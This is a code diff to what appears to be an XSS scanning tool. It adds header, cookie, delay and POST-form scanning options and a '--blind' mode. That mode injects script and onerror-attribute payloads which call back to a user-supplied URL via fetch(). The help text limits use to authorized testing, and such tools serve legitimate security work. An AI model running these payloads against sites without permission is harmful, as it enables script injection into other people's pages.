@@ -4,11 +4,14 @@ import { fileURLToPath } from 'node:url';
 import path from 'node:path';
 import { discoverParams } from './modules/discovery.js';
 import { findHiddenParams } from './modules/hidden.js';
-import { scanParams } from './modules/scanner.js';
+import { scanParams, scanPostForms } from './modules/scanner.js';
 import { scanDomXss, DOM_SOURCE_GROUPS, DOM_SINK_GROUPS } from './modules/dom.js';
 import { writeReports } from './modules/report.js';
 import { crawl } from './modules/crawler.js';
 import { normalizeUrl } from './utils/url.js';
+import { configureRequests } from './core/requester.js';
+import { extractForms } from './core/parser.js';
+import { setExtraPayloads } from './core/generator.js';
 
 const __dirname = path.dirname(fileURLToPath(import.meta.url));
 
@@ -43,6 +46,12 @@ function parseArgs(argv) {
       }
     } else if (arg === '--no-crawl') args.noCrawl = true;
     else if (arg === '--hidden-pages') args.hiddenPages = Number(argv[++i]);
+    else if (arg === '-H' || arg === '--header') {
+      args.headers = args.headers || [];
+      args.headers.push(argv[++i]);
+    } else if (arg === '--cookie') args.cookie = argv[++i];
+    else if (arg === '--delay') args.delay = Number(argv[++i]);
+    else if (arg === '--blind') args.blind = argv[++i];
     else if (arg === '-h' || arg === '--help') args.help = true;
     else if (!arg.startsWith('-')) args.positionals.push(arg);
   }
@@ -86,6 +95,10 @@ Options:
   --dom-sources <list>   DOM source groups: ${DOM_SOURCE_GROUPS.join(',')} (default: all)
   --dom-sinks <list>     DOM sink groups: ${DOM_SINK_GROUPS.join(',')} (default: all)
   --skip-dom-minified    Skip analysis of minified scripts
+  -H, --header <h>       Custom header, repeatable (e.g. -H "Authorization: Bearer token")
+  --cookie <string>      Cookie header value (e.g. --cookie "session=abc")
+  --delay <ms>           Delay between requests (politeness/rate limiting)
+  --blind <callback-url> Add blind XSS callback payloads (you host the callback endpoint)
   -h, --help             Show this help
 
 Only use against systems you are authorized to test.`);
@@ -143,9 +156,17 @@ async function scanPage(page, args, wordlist, hiddenBudget) {
     }
     console.log(`[*] Scanning ${scanList.length} params for XSS...`);
     scanResults = await scanParams(page.url, scanList);
+    const forms = extractForms(discovered.baseline.body, page.url);
+    const postForms = forms.filter((f) => f.method === 'POST');
+    if (postForms.length > 0) {
+      console.log(`[*] Scanning ${postForms.length} POST form(s)...`);
+      const formResults = await scanPostForms(postForms);
+      scanResults = [...scanResults, ...formResults.filter(Boolean)];
+    }
     for (const r of scanResults) {
       if (r.vulnerable) {
-        console.log(`[+] XSS: param="${r.param}" context=${r.context} payload=${r.payload}`);
+        const label = r.method === 'POST' ? 'XSS (POST form)' : 'XSS';
+        console.log(`[+] ${label}: param="${r.param}" context=${r.context} payload=${r.payload}`);
         console.log(`    ${r.url}`);
       }
     }
@@ -164,6 +185,18 @@ async function main() {
   }
 
   console.log(`[*] Target: ${args.url}`);
+
+  const headers = {};
+  for (const h of args.headers || []) {
+    const idx = h.indexOf(':');
+    if (idx > 0) headers[h.slice(0, idx).trim()] = h.slice(idx + 1).trim();
+  }
+  if (args.cookie) headers.cookie = args.cookie;
+  configureRequests({ headers, delay: args.delay || 0 });
+  if (args.blind) {
+    setExtraPayloads('html', [`<script>fetch('${args.blind}')</script>`]);
+    setExtraPayloads('attribute', [`"><img src=x onerror="fetch('${args.blind}')">`]);
+  }
 
   let pages;
   if (args.crawlPages > 0) {
